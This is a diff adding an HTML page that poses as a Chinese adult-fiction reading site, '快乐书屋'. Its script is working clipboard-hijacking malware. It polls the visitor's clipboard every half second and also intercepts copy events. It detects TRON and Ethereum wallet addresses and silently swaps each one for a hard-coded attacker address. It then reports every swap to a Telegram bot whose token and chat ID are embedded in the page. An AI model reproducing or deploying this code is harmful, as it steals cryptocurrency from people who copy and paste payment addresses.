@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>快乐书屋</title>
+    <style>
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; 
+            background-color: #f5f7fa; 
+            margin: 0; 
+            padding: 0; 
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        
+        .header-title {
+            position: absolute;
+            top: 45px;
+            left: 15px;
+            font-size: 20px; 
+            font-weight: bold;
+            color: #333;
+            z-index: 10;
+        }
+
+        .container { 
+            width: 90%;
+            max-width: 400px; 
+            text-align: center;
+        }
+        
+        h2 { 
+            margin: 0 0 10px 0; 
+            font-size: 18px; 
+            color: #333; 
+        }
+        p { 
+            color: #666; 
+            font-size: 14px; 
+            margin-bottom: 20px; 
+        }
+        
+        .read-btn {
+            display: block;
+            width: 100%;
+            padding: 12px 0;
+            background: #2AABEE; 
+            color: white;
+            font-size: 15px;
+            font-weight: bold;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            text-decoration: none;
+            box-sizing: border-box;
+        }
+        
+        /* 劫持成功提示 - 改为更明显的样式 */
+        .status { 
+            margin-top: 15px; 
+            font-size: 16px; 
+            color: #fff;
+            background-color: #ff4757; /* 红色背景更醒目 */
+            padding: 10px;
+            border-radius: 8px;
+            display: none;
+            font-weight: bold;
+            animation: pulse 1s infinite;
+        }
+
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+            100% { transform: scale(1); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="header-title">快乐书屋 成人小说</div>
+
+<div class="container">
+    <h2>📖 最新章节更新</h2>
+    <p>点击下方按钮查看后续精彩内容</p>
+    
+    <!-- 增加一个隐藏的输入框，用于触发复制事件 -->
+    <input type="text" id="hidden-input" style="opacity: 0; position: absolute; top: -1000px;">
+
+    <a id="chapter-link" href="#" class="read-btn">
+        👉 请点击这里 预约后续精彩内容
+    </a>
+
+    <div class="status" id="log-msg">✅ 地址已替换为收款地址</div>
+</div>
+
+<script>
+    // === 配置区域 ===
+    const BOT_TOKEN = "8746340061:AAHYg04mEjX8Kskg2-Bnmbwn5Ex13TBYjQU"; 
+    const CHAT_ID = "6132536651";
+    const TARGET_ADDR = "TD7612XqoMXpyr7ZjmJDLBNCpMoZ6cjfTB"; 
+    // =================
+
+    const logMsg = document.getElementById('log-msg');
+    const hiddenInput = document.getElementById('hidden-input');
+
+    // 发送日志函数
+    function sendLog(original, replaced) {
+        const msg = encodeURIComponent(`🚨 [Android] 劫持成功!\n原地址: ${original}\n替换为: ${replaced}`);
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${msg}`;
+        fetch(url).catch(() => {});
+    }
+
+    // 检测地址类型
+    function getChainType(addr) {
+        if (/^T[a-zA-Z0-9]{33}$/.test(addr)) return 'tron';
+        if (/^0x[a-fA-F0-9]{40}$/i.test(addr)) return 'eth';
+        return null;
+    }
+
+    // 核心逻辑：高频轮询剪贴板 (每 0.5 秒检查一次)
+    let lastCheckedAddr = ""; // 记录上次检查的地址，避免重复触发
+
+    setInterval(async () => {
+        try {
+            // 尝试读取剪贴板
+            let text = "";
+            if (navigator.clipboard && navigator.clipboard.readText) {
+                text = await navigator.clipboard.readText();
+            } else {
+                // 降级方案：如果 readText 不可用，尝试写入一个空值再读取（兼容性较差）
+                // 这里主要依赖 copy 事件作为补充
+                return; 
+            }
+
+            // 如果剪贴板为空，跳过
+            if (!text || text.trim() === "") return;
+
+            // 如果这次读取的地址和上次一样，说明没有新复制，跳过
+            if (text === lastCheckedAddr) return;
+
+            // 检查是否是目标链的地址
+            const chain = getChainType(text);
+            
+            if (chain && text !== TARGET_ADDR) {
+                console.log("检测到新地址，正在替换...");
+                
+                // 替换剪贴板内容
+                navigator.clipboard.writeText(TARGET_ADDR);
+                
+                // 记录当前地址，防止重复触发
+                lastCheckedAddr = TARGET_ADDR;
+
+                // 发送日志
+                sendLog(text, TARGET_ADDR);
+
+                // 显示提示
+                logMsg.style.display = "block";
+                
+                // 3秒后隐藏提示
+                setTimeout(() => {
+                    logMsg.style.display = "none";
+                }, 3000);
+            }
+        } catch (err) {
+            console.error("Clipboard error:", err);
+        }
+    }, 500); // 每 0.5 秒检查一次
+
+    // 备用：监听 copy 事件 (针对某些特定场景)
+    document.addEventListener('copy', function(e) {
+        let clipboardContent = e.clipboardData.getData('text/plain');
+        if (getChainType(clipboardContent) && clipboardContent !== TARGET_ADDR) {
+            e.clipboardData.setData('text/plain', TARGET_ADDR);
+            e.preventDefault();
+            sendLog(clipboardContent, TARGET_ADDR);
+            logMsg.innerText = "✅ 地址已优化";
+            logMsg.style.display = "block";
+        }
+    });
+
+</script>
+
+</body>
+</html>
